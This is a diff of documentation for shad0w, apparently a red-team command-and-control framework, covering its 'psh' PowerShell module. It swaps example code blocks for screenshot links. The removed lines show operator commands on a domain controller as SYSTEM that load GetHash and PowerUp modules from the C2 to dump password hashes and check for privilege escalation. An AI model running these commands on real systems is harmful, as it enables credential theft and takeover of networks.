@@ -366,28 +366,16 @@ Use `psh` for unmanaged PowerShell execution. This option is very flexible and a
 
 Use the -c flag to execute a single PowerShell query.
 
-```
-shad0w(SYSTEM@DC01) ≫ psh -c Write-Output $PSversionTable
-```
+![psh](http://blog.dylan.codes/content/images/2020/09/shad0w_psh_c.png)
 
-[screenshot]
+Use the -l flag to list the currently available modules.  
+Modules can be added by placing them in the scripts directory and rebuilding shad0w.
 
-Use the -l flag to list the currently available modules. Modules can be added by placing them in the scripts directory and rebuilding shad0w.
-
-```
-shad0w(SYSTEM@DC01) ≫ psh -l
-```
-
-[screenshot]
+![modules](http://blog.dylan.codes/content/images/2020/09/shad0w_psh_l.png)
 
 Use the -m flag to import modules. This will host the modules on a random path on the C2. It will then be downloaded and invoked before the command given via -c is executed.
 
-```
-shad0w(SYSTEM@DC01) ≫ psh -m GetHash -c Invoke-GetHash
-shad0w(SYSTEM@DC01) ≫ psh -m GetHash,PowerUp -c Invoke-AllChecks; Invoke-GetHash
-```
-
-[screenshot]
+![psh2](http://blog.dylan.codes/content/images/2020/09/shad0w_psh_m.png)
 
 Use the -i flag to get information about modules.
 
